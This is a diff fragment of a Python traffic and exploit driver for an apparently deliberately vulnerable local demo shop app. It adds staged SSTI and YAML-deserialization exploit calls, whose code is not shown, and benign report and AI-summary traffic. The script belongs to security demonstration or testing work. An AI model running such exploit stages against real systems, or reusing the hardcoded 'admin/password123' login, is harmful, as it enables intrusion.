+        # SSTI EXPLOIT (CVE-2025-64087)
+        # ================================================
+        exploit_state = "ssti_exploit"
+        if check_exploit_stop("SSTI"):
+            return
+        run_ssti_exploit(session)
+
+        # ================================================
+        # YAML DESERIALIZATION EXPLOIT (CVE-2018-1000210)
+        # ================================================
+        exploit_state = "yaml_deserialization_exploit"
+        if check_exploit_stop("YAML Deserialization"):
+            return
+        run_yaml_deserialization_exploit(session)
 
         exploit_state = "finished"
         log_exploit_output("Exploit execution completed successfully")
@@ -1617,7 +1998,7 @@ def traffic():
         
         # Successful login
         success_creds = {"username": "admin", "password": "password123"}
-        r = session.post("http://cargocats.localhost/login", data=success_creds, timeout=10, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/login", data=success_creds, timeout=10, allow_redirects=True)
         log_traffic_output(f"Successful login attempt - Status: {r.status_code}")
         
         # ================================================
@@ -1684,7 +2065,7 @@ def traffic():
             log_traffic_output(f"Using cat.jpg for image upload, size: {len(cat_image_data)} bytes")
         
         files = {'file': ('cat.jpg', cat_image_data, 'image/jpeg')}
-        r = session.post("http://cargocats.localhost/api/photos/upload", files=files, timeout=10, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/api/photos/upload", files=files, timeout=30, allow_redirects=False)
         log_traffic_output(f"Cat.jpg image upload - Status: {r.status_code}")
         
         # Parse the upload response to get the image path
@@ -1708,12 +2089,12 @@ def traffic():
         log_traffic_output(f"Non-existent image view test - Status: {r.status_code}")
         
         # Test upload without file parameter
-        r = session.post("http://cargocats.localhost/api/photos/upload", data={}, timeout=5, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/api/photos/upload", data={}, timeout=15, allow_redirects=False)
         log_traffic_output(f"Image upload without file test - Status: {r.status_code}")
         
         # Test upload with invalid file type (text file)
         invalid_files = {'file': ('test.txt', b'This is not an image', 'text/plain')}
-        r = session.post("http://cargocats.localhost/api/photos/upload", files=invalid_files, timeout=5, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/api/photos/upload", files=invalid_files, timeout=15, allow_redirects=False)
         log_traffic_output(f"Invalid file upload test - Status: {r.status_code}")
         
         # Add new cat with image
@@ -1722,12 +2103,12 @@ def traffic():
             "type": "Persian", 
             "image": f"/api/photos/view?path={uploaded_image_path}" if uploaded_image_path else None
         }
-        r = session.post("http://cargocats.localhost/api/cats", json=cat_data_with_image, timeout=5, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/api/cats", json=cat_data_with_image, timeout=15, allow_redirects=False)
         log_traffic_output(f"Cats API POST new cat with image - Status: {r.status_code}")
         
         # Add new cat without image (original test)
         cat_data = {"name": "muppet_no_image", "type": "Persian", "image": None}
-        r = session.post("http://cargocats.localhost/api/cats", json=cat_data, timeout=5, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/api/cats", json=cat_data, timeout=15, allow_redirects=False)
         log_traffic_output(f"Cats API POST new cat without image - Status: {r.status_code}")
         
         # Test DELETE cat endpoint using a separate session (not logged in)
@@ -1813,7 +2194,7 @@ def traffic():
                 "id": 1
             }
         }
-        r = session.post("http://cargocats.localhost/api/webhook/test-shipment-notification", json=test_notification_body, timeout=5, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/api/webhook/test-shipment-notification", json=test_notification_body, timeout=30, allow_redirects=False)
         log_traffic_output(f"Webhook API POST test-shipment-notification - Status: {r.status_code}")
         
         webhook_body = {"notificationUrl": "https://contrastsecurity.com", "webhookMethod": "GET"}
@@ -1821,7 +2202,7 @@ def traffic():
         log_traffic_output(f"Webhook API PATCH shipments/1/webhook - Status: {r.status_code}")
         
         body = {"url": "contrastsecurity.com"}
-        r = session.post("http://cargocats.localhost/api/webhook/test-connection", json=body, timeout=5, allow_redirects=False)
+        r = session.post("http://cargocats.localhost/api/webhook/test-connection", json=body, timeout=30, allow_redirects=False)
         log_traffic_output(f"Webhook API POST test-connection - Status: {r.status_code}")
 
         # ================================================
@@ -1893,6 +2274,81 @@ def traffic():
         r = session.post("http://cargocats.localhost/api/labels/generate", json=label_data, timeout=10, allow_redirects=False)
         log_traffic_output(f"Label generation API POST - Status: {r.status_code}")
         
+        # ================================================
+        # PHASE 9: REPORT GENERATION
+        # ================================================
+        traffic_state = "report_generation"
+        log_traffic_output("Phase 9: Report generation")
+        
+        # Visit reports page
+        r = session.get("http://cargocats.localhost/reports", timeout=5, allow_redirects=False)
+        log_traffic_output(f"Visited reports page - Status: {r.status_code}")
+        
+        # Check report service health
+        r = session.get("http://cargocats.localhost/api/reports/health", timeout=5, allow_redirects=False)
+        log_traffic_output(f"Report service health check - Status: {r.status_code}")
+        
+        # Generate a normal shipping report
+        report_data = {
+            "template": "Cargo Cats Shipping Report\n\nShipment ID: ${shipmentId}\nRecipient: ${recipientName}\nFrom: ${origin}\nTo: ${destination}\nDate: ${date}\nCarrier: ${company}\n\nStatus: In Transit",
+            "shipmentId": "SHIP-48460B74",
+            "recipientName": "Jane Smith",
+            "origin": "Portland, OR",
+            "destination": "Austin, TX"
+        }
+        r = session.post("http://cargocats.localhost/api/reports/generate", json=report_data, timeout=60, allow_redirects=False)
+        log_traffic_output(f"Report generation POST - Status: {r.status_code}")
+
+        # Simulate clicking "Generate Summary" button with the rendered report text
+        try:
+            report_result = r.json()
+            if report_result.get("success") and report_result.get("output"):
+                summary_data = {"reportText": report_result["output"]}
+                r2 = session.post("http://cargocats.localhost/api/reports/summarize", json=summary_data, timeout=120, allow_redirects=False)
+                log_traffic_output(f"Report AI summary POST (ollama) - Status: {r2.status_code}")
+        except Exception as e:
+            log_traffic_output(f"Report summary skipped: {str(e)}", "WARNING")
+
+        # Generate a second report with different data
+        report_data_2 = {
+            "template": "Delivery Confirmation\n\nPackage ${shipmentId} for ${recipientName} has been delivered from ${origin} to ${destination}.",
+            "shipmentId": "SHIP-7B3F19A2",
+            "recipientName": "Bob Johnson",
+            "origin": "Seattle, WA",
+            "destination": "Denver, CO"
+        }
+        r = session.post("http://cargocats.localhost/api/reports/generate", json=report_data_2, timeout=60, allow_redirects=False)
+        log_traffic_output(f"Second report generation POST - Status: {r.status_code}")
+
+        # ================================================
+        # PHASE 10: AI API INTEGRATION
+        # ================================================
+        if traffic_ai_phase_enabled:
+            traffic_state = "ai_integration"
+            log_traffic_output("Phase 10: AI API integration")
+
+            ai_available = False
+            # AI service health check
+            try:
+                r = session.get("http://cargocats.localhost/api/ai/health", timeout=60, allow_redirects=False)
+                log_traffic_output(f"AI service health check - Status: {r.status_code}")
+                # Treat 2xx and 3xx as available (includes redirects); 4xx/5xx as unavailable
+                ai_available = (r.status_code < 400)
+            except Exception as e:
+                log_traffic_output(f"AI health check failed: {str(e)}", "WARNING")
+
+            # Only make the slower OpenAI call when AI is actually enabled/healthy.
+            if ai_available:
+                try:
+                    r = session.get("http://cargocats.localhost/api/ai/openai?prompt=What%20are%20the%20best%20practices%20for%20shipping%20cats%20safely?", timeout=60, allow_redirects=False)
+                    log_traffic_output(f"AI OpenAI API call - Status: {r.status_code}")
+                except Exception as e:
+                    log_traffic_output(f"AI OpenAI call failed: {str(e)}", "WARNING")
+            else:
+                log_traffic_output("AI phase skipped: AI service is disabled or unavailable", "WARNING")
+        else:
+            log_traffic_output("Phase 10 skipped: TRAFFIC_AI_PHASE_ENABLED is false")
+
         traffic_state = "finished"
         log_traffic_output("Traffic generation completed successfully")
         
